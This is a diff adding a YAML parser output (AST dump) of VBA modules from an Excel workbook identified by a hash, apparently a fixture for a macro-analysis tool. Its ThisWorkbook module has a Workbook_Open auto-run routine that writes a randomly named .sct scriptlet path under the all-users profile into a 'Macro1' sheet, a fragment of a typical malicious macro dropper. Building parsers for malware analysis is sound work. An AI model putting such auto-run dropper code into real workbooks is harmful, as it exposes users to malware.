@@ -1,0 +1,277 @@
+case: 0ff427596f6dd368c22a36acbe5add4f97ffe792f9c6a9ef2ab44dd4a25979ce
+modules:
+- path: scripts/xl/vbaProject.bin/Sheet1.cls
+  ast:
+    items:
+    - type: attribute
+      line: 1
+      name: VB_Name
+      value: '"Sheet1"'
+    - type: attribute
+      line: 2
+      name: VB_Base
+      value: '"0{00020820-0000-0000-C000-000000000046}"'
+    - type: attribute
+      line: 3
+      name: VB_GlobalNameSpace
+      value: 'False'
+    - type: attribute
+      line: 4
+      name: VB_Creatable
+      value: 'False'
+    - type: attribute
+      line: 5
+      name: VB_PredeclaredId
+      value: 'True'
+    - type: attribute
+      line: 6
+      name: VB_Exposed
+      value: 'True'
+    - type: attribute
+      line: 7
+      name: VB_TemplateDerived
+      value: 'False'
+    - type: attribute
+      line: 8
+      name: VB_Customizable
+      value: 'True'
+    diagnostics: []
+  expressions: []
+- path: scripts/xl/vbaProject.bin/Sheet2.cls
+  ast:
+    items:
+    - type: attribute
+      line: 1
+      name: VB_Name
+      value: '"Sheet2"'
+    - type: attribute
+      line: 2
+      name: VB_Base
+      value: '"0{00020820-0000-0000-C000-000000000046}"'
+    - type: attribute
+      line: 3
+      name: VB_GlobalNameSpace
+      value: 'False'
+    - type: attribute
+      line: 4
+      name: VB_Creatable
+      value: 'False'
+    - type: attribute
+      line: 5
+      name: VB_PredeclaredId
+      value: 'True'
+    - type: attribute
+      line: 6
+      name: VB_Exposed
+      value: 'True'
+    - type: attribute
+      line: 7
+      name: VB_TemplateDerived
+      value: 'False'
+    - type: attribute
+      line: 8
+      name: VB_Customizable
+      value: 'True'
+    diagnostics: []
+  expressions: []
+- path: scripts/xl/vbaProject.bin/ThisWorkbook.cls
+  ast:
+    items:
+    - type: attribute
+      line: 1
+      name: VB_Name
+      value: '"ThisWorkbook"'
+    - type: attribute
+      line: 2
+      name: VB_Base
+      value: '"0{00020819-0000-0000-C000-000000000046}"'
+    - type: attribute
+      line: 3
+      name: VB_GlobalNameSpace
+      value: 'False'
+    - type: attribute
+      line: 4
+      name: VB_Creatable
+      value: 'False'
+    - type: attribute
+      line: 5
+      name: VB_PredeclaredId
+      value: 'True'
+    - type: attribute
+      line: 6
+      name: VB_Exposed
+      value: 'True'
+    - type: attribute
+      line: 7
+      name: VB_TemplateDerived
+      value: 'False'
+    - type: attribute
+      line: 8
+      name: VB_Customizable
+      value: 'True'
+    - type: procedure
+      procedure:
+        line: 9
+        end_line: 11
+        name: Workbook_Open
+        kind: sub
+        visibility: default
+        is_static: false
+        parameters: []
+        return_type: null
+        body:
+        - line: 10
+          kind:
+            type: assignment
+            target:
+              source: ActiveWorkbook.Sheets("Macro1").Range("A1").Value
+              kind:
+                type: member
+                target:
+                  source: ActiveWorkbook.Sheets("Macro1").Range("A1")
+                  kind:
+                    type: call
+                    callee:
+                      source: ActiveWorkbook.Sheets("Macro1").Range
+                      kind:
+                        type: member
+                        target:
+                          source: ActiveWorkbook.Sheets("Macro1")
+                          kind:
+                            type: call
+                            callee:
+                              source: ActiveWorkbook.Sheets
+                              kind:
+                                type: member
+                                target:
+                                  source: ActiveWorkbook
+                                  kind:
+                                    type: identifier
+                                    name: ActiveWorkbook
+                                member: Sheets
+                            args:
+                            - name: null
+                              value:
+                                source: '"Macro1"'
+                                kind:
+                                  type: literal
+                                  literal: string
+                                  value: Macro1
+                        member: Range
+                    args:
+                    - name: null
+                      value:
+                        source: '"A1"'
+                        kind:
+                          type: literal
+                          literal: string
+                          value: A1
+                member: Value
+            value:
+              source: Environ("allusersprofile") & "\NKtieMEFYtpS.sct"
+              kind:
+                type: binary
+                operator: '&'
+                left:
+                  source: Environ("allusersprofile")
+                  kind:
+                    type: call
+                    callee:
+                      source: Environ
+                      kind:
+                        type: identifier
+                        name: Environ
+                    args:
+                    - name: null
+                      value:
+                        source: '"allusersprofile"'
+                        kind:
+                          type: literal
+                          literal: string
+                          value: allusersprofile
+                right:
+                  source: '"\NKtieMEFYtpS.sct"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: \NKtieMEFYtpS.sct
+            set: false
+            explicit_let: false
+    diagnostics: []
+  expressions:
+  - line: 10
+    context: assignment.target
+    expression:
+      source: ActiveWorkbook.Sheets("Macro1").Range("A1").Value
+      kind:
+        type: member
+        target:
+          source: ActiveWorkbook.Sheets("Macro1").Range("A1")
+          kind:
+            type: call
+            callee:
+              source: ActiveWorkbook.Sheets("Macro1").Range
+              kind:
+                type: member
+                target:
+                  source: ActiveWorkbook.Sheets("Macro1")
+                  kind:
+                    type: call
+                    callee:
+                      source: ActiveWorkbook.Sheets
+                      kind:
+                        type: member
+                        target:
+                          source: ActiveWorkbook
+                          kind:
+                            type: identifier
+                            name: ActiveWorkbook
+                        member: Sheets
+                    args:
+                    - name: null
+                      value:
+                        source: '"Macro1"'
+                        kind:
+                          type: literal
+                          literal: string
+                          value: Macro1
+                member: Range
+            args:
+            - name: null
+              value:
+                source: '"A1"'
+                kind:
+                  type: literal
+                  literal: string
+                  value: A1
+        member: Value
+  - line: 10
+    context: assignment.value
+    expression:
+      source: Environ("allusersprofile") & "\NKtieMEFYtpS.sct"
+      kind:
+        type: binary
+        operator: '&'
+        left:
+          source: Environ("allusersprofile")
+          kind:
+            type: call
+            callee:
+              source: Environ
+              kind:
+                type: identifier
+                name: Environ
+            args:
+            - name: null
+              value:
+                source: '"allusersprofile"'
+                kind:
+                  type: literal
+                  literal: string
+                  value: allusersprofile
+        right:
+          source: '"\NKtieMEFYtpS.sct"'
+          kind:
+            type: literal
+            literal: string
+            value: \NKtieMEFYtpS.sct
